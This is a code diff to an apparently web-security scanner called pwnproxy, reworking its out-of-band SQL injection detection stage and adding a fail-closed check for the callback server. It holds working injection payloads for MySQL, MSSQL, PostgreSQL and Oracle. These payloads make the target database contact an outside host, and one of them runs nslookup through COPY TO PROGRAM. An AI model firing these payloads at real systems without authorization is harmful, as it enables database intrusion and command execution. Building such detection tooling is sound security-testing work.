@@ -3,6 +3,7 @@ import re
 import time
 
 from pwnproxy.shared.canary import get_registry
+from pwnproxy.shared.http_server import get_server
 from pwnproxy.shared.models import Flow
 from pwnproxy.shared.scan.content_types import (
     header_value,
@@ -397,6 +398,21 @@ class TimeBlindStage(DetectionStage):
 
 
 class OOBStage(DetectionStage):
+    """Out-of-Band SQL injection detection via callback canary.
+
+    Of the four payloads sent, only the Oracle ``UTL_HTTP.request`` one is
+    confirmable today: it makes the SQL engine fetch a real HTTP URL built by
+    ``HTTPCallbackServer.get_callback_url``, so a canary hit in the registry
+    is direct evidence. The other three carry syntactically valid
+    out-of-band attempts toward ``server.host`` on channels pwnproxy does not
+    listen on — SMB (``LOAD_FILE``/``xp_dirtree``) and DNS (``nslookup``) —
+    so they can only produce best-effort misses, never a confirmed finding.
+
+    Fail-closed when the callback server is not running: no payloads are
+    sent, no finding is emitted, and the skip is visible in
+    ``StageResult.errors``.
+    """
+
     order = 3
     min_depth = DetectionDepth.DEEP
     capability = "oob-sqli"
@@ -409,6 +425,18 @@ class OOBStage(DetectionStage):
         findings: list[Finding] = []
         confirmed: set[tuple] = set()
 
+        server = await get_server()
+        if not server.is_running:
+            logger.debug("OOBStage: callback server not running, fail-closed")
+            return StageResult(
+                findings=findings,
+                confirmed_points=confirmed,
+                errors=[
+                    "OOB callback server not running — "
+                    "SQLi OOB confirmation skipped"
+                ],
+            )
+
         registry = get_registry()
 
         for point in injection_points:
@@ -416,13 +444,24 @@ class OOBStage(DetectionStage):
                 break
             scan_id = f"sqli-oob-{flow.id}-{point.name}"
             canary = registry.create(scan_id)
-            callback_url = f"http://oob.pwnproxy/{canary.token}"
+            # The one confirmable channel: a real HTTP GET by the SQL engine,
+            # so the canary hit is direct evidence of injection.
+            callback_url = server.get_callback_url(canary.token)
+            oracle_payload = f"' OR UTL_HTTP.request('{callback_url}')-- "
 
             payloads = [
-                f"' OR LOAD_FILE('\\\\{callback_url}\\x')-- ",
-                f"'; DECLARE @q VARCHAR(8000); EXEC master.dbo.xp_dirtree '\\\\{callback_url}\\x';-- ",
-                f"' OR COPY (SELECT '') TO PROGRAM 'nslookup {callback_url}'-- ",
-                f"' OR UTL_HTTP.request('{callback_url}')-- ",
+                # MySQL LOAD_FILE: valid UNC path (\\host\share); triggers an
+                # outbound SMB attempt toward the bind host. pwnproxy has no
+                # SMB listener, so this can never confirm via the HTTP canary.
+                f"' OR LOAD_FILE('\\\\{server.host}\\x')-- ",
+                # MSSQL xp_dirtree: same SMB channel and same limitation as above.
+                f"'; DECLARE @q VARCHAR(8000); EXEC master.dbo.xp_dirtree '\\\\{server.host}\\x';-- ",
+                # PostgreSQL COPY TO PROGRAM runs nslookup, which resolves DNS
+                # hostnames (not URLs). pwnproxy listens on no DNS port today,
+                # so this stays a best-effort probe for an external
+                # collaborator DNS server; it cannot confirm here either.
+                f"' OR COPY (SELECT '') TO PROGRAM 'nslookup {server.host}'-- ",
+                oracle_payload,
             ]
 
             for payload_text in payloads:
@@ -435,7 +474,7 @@ class OOBStage(DetectionStage):
 
             hit = registry.get(canary.token)
             if hit and hit.callback_received:
-                req = self._replayer.build_payload_request(point, payloads[0], evasion_level=self._evasion)
+                req = self._replayer.build_payload_request(point, oracle_payload, evasion_level=self._evasion)
                 findings.append(Finding(
                     scanner="sqli",
                     url=point.url,
@@ -445,7 +484,7 @@ class OOBStage(DetectionStage):
                     technique="oob",
                     severity="high",
                     confidence="confirmed",
-                    payload=payloads[0],
+                    payload=oracle_payload,
                     evidence=f"OOB callback received from {hit.callback_ip}",
                     extra={"dbms": "multi", "oob_token": canary.token},
                     request_data=_serialize_request(req),
